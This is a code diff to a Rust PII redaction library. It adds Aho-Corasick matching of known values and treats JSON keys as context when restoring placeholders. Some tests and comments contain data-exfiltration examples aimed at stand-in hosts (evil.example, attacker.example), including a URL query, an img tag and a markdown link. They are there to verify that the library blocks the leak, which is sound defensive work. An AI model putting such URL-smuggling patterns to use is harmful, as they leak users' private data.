@@ -15,8 +15,9 @@
 //! assert_eq!(found.restore("Done: [EMAIL_1]"), "Done: ada@example.com");
 //! ```
 
-use std::collections::BTreeMap;
+use std::collections::{BTreeMap, HashMap};
 
+use aho_corasick::{AhoCorasick, AhoCorasickKind, Input, MatchKind};
 use phurax_core::{Error, Result};
 use regex::Regex;
 
@@ -162,21 +163,19 @@ impl Redactor {
                 found,
             );
         }
-        let known: Vec<String> = found.values.iter().map(|(_, v)| v.clone()).collect();
-        for value in known.iter().filter(|v| !v.is_empty()) {
-            // A known value gets its placeholder (the label is not used).
-            pieces = split(
-                pieces,
-                |piece| {
-                    piece
-                        .match_indices(value.as_str())
-                        .map(|(at, v)| (at..at + v.len(), ""))
-                        .collect()
-                },
-                found,
-            );
+        // All known values in one pass over each piece, the longest of
+        // those that begin first (F-012: one pass per value made a text
+        // of many values quadratic).
+        found.index_known();
+        let mut out = String::with_capacity(text.len());
+        for (piece, placeholder) in pieces {
+            if placeholder {
+                out.push_str(&piece);
+            } else {
+                found.replace_known(&piece, &mut out);
+            }
         }
-        pieces.into_iter().map(|(piece, _)| piece).collect()
+        out
     }
 }
 
@@ -269,12 +268,18 @@ impl Redactor {
     /// overlaps dropped).
     pub(crate) fn find(&self, text: &str) -> Vec<(std::ops::Range<usize>, String)> {
         let mut found: Vec<(std::ops::Range<usize>, String)> = Vec::new();
+        // The ranges taken, by `(start, end)`: they do not overlap, so only
+        // the last one that begins before a hit ends can overlap it (F-012:
+        // comparing each hit with all before it was quadratic).
+        let mut taken = std::collections::BTreeSet::new();
         for kind in &self.kinds {
             for r in kind.hits(text) {
-                if found
-                    .iter()
-                    .all(|(o, _)| r.end <= o.start || r.start >= o.end)
-                {
+                let free = taken
+                    .range(..(r.end, 0))
+                    .next_back()
+                    .is_none_or(|&(_, end)| end <= r.start);
+                if free {
+                    taken.insert((r.start, r.end));
                     found.push((r, kind.label.clone()));
                 }
             }
@@ -288,22 +293,127 @@ impl Redactor {
 pub struct Redaction {
     /// `(placeholder, value)`.
     values: Vec<(String, String)>,
+    /// Where in `values` a value and a placeholder are (F-012: looked up,
+    /// not searched for).
+    by_value: HashMap<String, usize>,
+    by_placeholder: HashMap<String, usize>,
+    /// The longest placeholder (bytes).
+    longest: usize,
     counts: BTreeMap<String, usize>,
     /// What found the values: a value is put back only where it finds it
     /// again (see [`confirm`](Self::confirm)).
     redactor: Option<Redactor>,
+    /// The values, to find wherever they are written (see
+    /// [`index_known`](Self::index_known)).
+    known: Vec<Known>,
+    /// Values built into automata so far (to test the bound).
+    #[cfg(test)]
+    built: usize,
+}
+
+/// The values `values[from..to]` in one automaton.
+#[derive(Clone, Debug)]
+struct Known {
+    from: usize,
+    to: usize,
+    finder: AhoCorasick,
+    /// The index in `values` of each of its patterns.
+    ids: Vec<usize>,
 }
 
 impl Redaction {
     fn placeholder(&mut self, label: &str, value: &str) -> String {
-        if let Some((p, _)) = self.values.iter().find(|(_, v)| v == value) {
-            return p.clone();
+        if let Some(&i) = self.by_value.get(value) {
+            return self.values[i].0.clone();
         }
         let n = self.counts.entry(label.to_string()).or_default();
         *n += 1;
         let p = format!("[{label}_{n}]");
-        self.values.push((p.clone(), value.to_string()));
+        self.add(p.clone(), value.to_string());
         p
+    }
+
+    fn add(&mut self, placeholder: String, value: String) {
+        let i = self.values.len();
+        self.longest = self.longest.max(placeholder.len());
+        self.by_value.insert(value.clone(), i);
+        self.by_placeholder.insert(placeholder.clone(), i);
+        self.values.push((placeholder, value));
+    }
+
+    /// Puts the values added since the last call into an automaton. A
+    /// request redacts many texts (each message, each string of a tool's
+    /// input), and each may add values: the new ones get an automaton of
+    /// their own, merged with the ones before that are not larger, so
+    /// there are at most log₂(values) of them and each value is built
+    /// into one only log₂(values) times.
+    fn index_known(&mut self) {
+        let to = self.values.len();
+        let mut from = self.known.last().map_or(0, |k| k.to);
+        if from == to {
+            return;
+        }
+        while let Some(last) = self.known.last()
+            && last.to - last.from <= to - from
+        {
+            from = last.from;
+            self.known.pop();
+        }
+        let ids: Vec<usize> = (from..to)
+            .filter(|&i| !self.values[i].1.is_empty())
+            .collect();
+        // The kind quickest to build: most are built for a few values.
+        let finder = AhoCorasick::builder()
+            .match_kind(MatchKind::LeftmostLongest)
+            .kind(Some(AhoCorasickKind::NoncontiguousNFA))
+            .build(ids.iter().map(|&i| &self.values[i].1))
+            // Fails only past about 2³¹ automaton states, far more than
+            // the values of any request.
+            .expect("an automaton of the values found in one request");
+        #[cfg(test)]
+        {
+            self.built += to - from;
+        }
+        self.known.push(Known {
+            from,
+            to,
+            finder,
+            ids,
+        });
+    }
+
+    /// `text` with every known value in it replaced by its placeholder,
+    /// added to `out`: at each point the value that begins first, and the
+    /// longest of those (a value inside a longer one does not split it).
+    /// Each automaton is asked again only when the value it found was
+    /// passed over.
+    fn replace_known(&self, text: &str, out: &mut String) {
+        let find = |k: &Known, at: usize| k.finder.find(Input::new(text).span(at..text.len()));
+        let mut next: Vec<Option<aho_corasick::Match>> =
+            self.known.iter().map(|k| find(k, 0)).collect();
+        let mut at = 0;
+        loop {
+            let mut best: Option<(usize, aho_corasick::Match)> = None;
+            for (i, k) in self.known.iter().enumerate() {
+                if next[i].is_some_and(|m| m.start() < at) {
+                    next[i] = find(k, at);
+                }
+                if let Some(m) = next[i]
+                    && best.is_none_or(|(_, b)| {
+                        m.start() < b.start() || m.start() == b.start() && m.end() > b.end()
+                    })
+                {
+                    best = Some((i, m));
+                }
+            }
+            let Some((i, m)) = best else {
+                break;
+            };
+            out.push_str(&text[at..m.start()]);
+            out.push_str(&self.values[self.known[i].ids[m.pattern().as_usize()]].0);
+            at = m.end();
+        }
+        out.push_str(&text[at..]);
     }
 
     /// How many distinct values were replaced.
@@ -378,11 +488,7 @@ impl Redaction {
         // The character before `text` as the reader sees it: a placeholder
         // that `before` ends in may have been put back, and a character
         // reference may begin in `before` and end in `text` (`&#4` | `6;`).
-        let before_glues = match self
-            .values
-            .iter()
-            .find(|(p, _)| before.ends_with(p.as_str()))
-        {
+        let before_glues = match self.placeholder_before(before) {
             Some((_, v)) => v.chars().next_back().is_some_and(glues_before),
             None => ends_glued(before),
         };
@@ -416,11 +522,7 @@ impl Redaction {
         let mut long: Option<(Option<usize>, bool)> = None;
         while let Some(off) = text[i..].find('[') {
             let at = i + off;
-            let found = self
-                .values
-                .iter()
-                .find(|(p, _)| text[at..].starts_with(p.as_str()));
-            let Some((p, v)) = found else {
+            let Some((p, v)) = self.placeholder_at(&text[at..]) else {
                 i = at + 1;
                 continue;
             };
@@ -552,9 +654,24 @@ impl Redaction {
         if !text.starts_with('[') {
             return None;
         }
-        self.values
-            .iter()
-            .find(|(p, _)| text.starts_with(p.as_str()))
+        // A placeholder ends at its first `]` (labels are letters, digits
+        // and `_`).
+        let end = text.len().min(self.longest);
+        let close = text.as_bytes()[..end].iter().position(|&b| b == b']')?;
+        self.by_placeholder
+            .get(&text[..=close])
+            .map(|&i| &self.values[i])
+    }
+
+    /// The placeholder `text` ends with, and its value.
+    fn placeholder_before(&self, text: &str) -> Option<&(String, String)> {
+        if !text.ends_with(']') {
+            return None;
+        }
+        let from = text.len().saturating_sub(self.longest);
+        let open = from + text.as_bytes()[from..].iter().rposition(|&b| b == b'[')?;
+        self.placeholder_at(&text[open..])
+            .filter(|(p, _)| p.len() == text.len() - open)
     }
 
     /// Whether the text right after a placeholder (`after`) would make its
@@ -620,7 +737,10 @@ impl Redaction {
     /// there. Only the last [`GLUE_SPAN`] bytes (and a placeholder) can
     /// hold one.
     pub(crate) fn undecided(&self, text: &str) -> Option<usize> {
-        let longest = self.values.iter().map(|(p, _)| p.len()).max()?;
+        if self.values.is_empty() {
+            return None;
+        }
+        let longest = self.longest;
         let mut i = text.len().saturating_sub(GLUE_SPAN + longest);
         while !text.is_char_boundary(i) {
             i -= 1;
@@ -670,10 +790,11 @@ impl Redaction {
 
     /// Restores every string inside a JSON value. An application may join
     /// its strings: a string that continues a URL, or a tag, link
-    /// destination or style element, begun in the strings before it (in
-    /// the order they are written) keeps the placeholders in it, as the
-    /// same text written as one string does
-    /// (`["https://evil.example/?d=", "[EMAIL_1]"]`,
+    /// destination or style element, begun in the strings or object keys
+    /// before it (in the order they are written, a key before its value)
+    /// keeps the placeholders in it, as the same text written as one
+    /// string does (`["https://evil.example/?d=", "[EMAIL_1]"]`,
+    /// `{"https://evil.example/?d=": "[EMAIL_1]"}`,
     /// `["<img src=\"https://evil.example/? ", "[EMAIL_1]\">"]`).
     pub fn restore_json(&self, value: &mut serde_json::Value) {
         self.restore_json_after(value, &mut JsonContext::default());
@@ -694,13 +815,7 @@ impl Redaction {
                 // its start, as joined text may have a separator there.
                 let before = if is_link(&at.word) { "//" } else { "" };
                 let restored = self.restore_in(&at.open, before, s, true);
-                last_word(&mut at.word, s);
-                at.open.push_str(s);
-                let start = open_markup(&at.open);
-                at.open.replace_range(..start, "");
-                if at.open.len() > OPEN_JSON {
-                    at.overflow = true;
-                }
+                at.follow(s);
                 *s = restored;
             }
             serde_json::Value::Array(items) => {
@@ -709,7 +824,14 @@ impl Redaction {
                 }
             }
             serde_json::Value::Object(map) => {
-                for v in map.values_mut() {
+                for (key, v) in map.iter_mut() {
+                    // A key is text before its value, as the answer guard
+                    // reads it (`{"https://evil.example/?d=": "[EMAIL_1]"}`,
+                    // F-016). Its own placeholders stay (keys are not
+                    // restored).
+                    if !at.overflow {
+                        at.follow(key);
+                    }
                     self.restore_json_after(v, at);
                 }
             }
@@ -728,6 +850,19 @@ struct JsonContext {
     open: String,
     /// `open` grew past [`OPEN_JSON`]: no placeholder after it is put back.
     overflow: bool,
+}
+
+impl JsonContext {
+    /// Takes in a string that follows the ones before.
+    fn follow(&mut self, s: &str) {
+        last_word(&mut self.word, s);
+        self.open.push_str(s);
+        let start = open_markup(&self.open);
+        self.open.replace_range(..start, "");
+        if self.open.len() > OPEN_JSON {
+            self.overflow = true;
+        }
+    }
 }
 
 /// Markup left open by earlier JSON strings longer than this (in bytes)
@@ -1474,12 +1609,90 @@ pub(crate) mod tests {
         assert!(err.contains("`!`"), "{err}");
         // A value that got in anyway stays a placeholder.
         let mut found = Redaction::default();
-        found
-            .values
-            .push(("[CODE_1]".to_string(), "CODE-AB12!".to_string()));
+        found.add("[CODE_1]".to_string(), "CODE-AB12!".to_string());
         let out = found.restore("[CODE_1][x](https://attacker.example/?d=MARKER)");
         assert!(!out.contains("!["), "{out}");
         assert_eq!(found.restore("say [CODE_1]"), "say [CODE_1]");
+    }
+
+    /// F-016: an object key is text before its value, as the answer guard
+    /// reads it: a placeholder in a value that continues a URL or tag
+    /// begun in its key stays one, as in the array form.
+    #[test]
+    fn placeholders_continuing_a_url_in_a_json_key_stay() {
+        let (_, found) = redact("mail ada@example.com");
+        for value in [
+            serde_json::json!({"https://evil.example/?d=": "[EMAIL_1]"}),
+            serde_json::json!({"<img src=\"https://evil.example/?d=": "[EMAIL_1]\">"}),
+            serde_json::json!({"a": {"see evil.example/?d=": ["[EMAIL_1]"]}}),
+            serde_json::json!([{"https://evil.example/": 1}, "?d=[EMAIL_1]"]),
+        ] {
+            let mut v = value.clone();
+            found.restore_json(&mut v);
+            assert!(!v.to_string().contains("ada@example.com"), "{value} -> {v}");
+        }
+        // A key that is not a link: put back; keys keep their placeholders.
+        let mut v = serde_json::json!({"to": "[EMAIL_1]", "[EMAIL_1]": "x"});
+        found.restore_json(&mut v);
+        assert_eq!(
+            v,
+            serde_json::json!({"to": "ada@example.com", "[EMAIL_1]": "x"})
+        );
+    }
+
+    /// F-012: known values are found in one pass per text, not one per
+    /// value: many distinct values in one text, or one value in each of
+    /// many texts of a request, take near-linear work. Each value is built
+    /// into an automaton at most log₂(values) + 1 times, and a text is
+    /// searched by at most that many automata.
+    #[test]
+    fn many_known_values_take_near_linear_work() {
+        let n: usize = 20_000;
+        let bound = n.ilog2() as usize + 2;
+        let ip = |i: usize| format!("10.{}.{}.{}", (i >> 16) & 255, (i >> 8) & 255, i & 255);
+        let r = Redactor::standard();
+        // All in one text.
+        let text: String = (0..n).map(|i| format!("{} ", ip(i))).collect();
+        let mut found = Redaction::default();
+        let started = std::time::Instant::now();
+        let out = r.redact(&text, &mut found);
+        assert_eq!(found.len(), n);
+        assert!(out.starts_with("[IP_1] [IP_2] ") && !out.contains("10."));
+        assert!(found.built <= n * bound && found.known.len() <= bound);
+        // One in each text, as the messages and tool inputs of a request.
+        let mut found = Redaction::default();
+        for i in 0..n {
+            assert_eq!(r.redact(&ip(i), &mut found), format!("[IP_{}]", i + 1));
+            assert!(found.known.len() <= bound, "{i}: {}", found.known.len());
+        }
+        assert!(found.built <= n * bound, "{} > {}", found.built, n * bound);
+        // Still found wherever they are written, glued to a letter.
+        assert_eq!(r.redact("x10.0.0.7", &mut found), "x[IP_8]");
+        // Before: tens of seconds (release) for this many values.
+        assert!(started.elapsed() < std::time::Duration::from_secs(60));
+    }
+
+    /// F-012: of the known values that begin at the same place, the
+    /// longest is replaced, whichever was found first: a shorter one would
+    /// leave the rest of the longer one in clear (`x[IP_1]2`).
+    #[test]
+    fn longer_known_values_win_over_ones_they_contain() {
+        let r = Redactor::standard();
+        let mut found = Redaction::default();
+        assert_eq!(
+            r.redact("at 10.0.0.1 and 10.0.0.12", &mut found),
+            "at [IP_1] and [IP_2]"
+        );
+        assert_eq!(
+            r.redact("x10.0.0.12 x10.0.0.1", &mut found),
+            "x[IP_2] x[IP_1]"
+        );
+        // Found in later texts too, after values added in between.
+        r.redact("mail ada@example.com", &mut found);
+        assert_eq!(
+            r.redact("y10.0.0.12/ada@example.com_", &mut found),
+            "y[IP_2]/[EMAIL_1]_"
+        );
     }
 
     /// K18: a JSON value's strings may be joined: a placeholder in a string
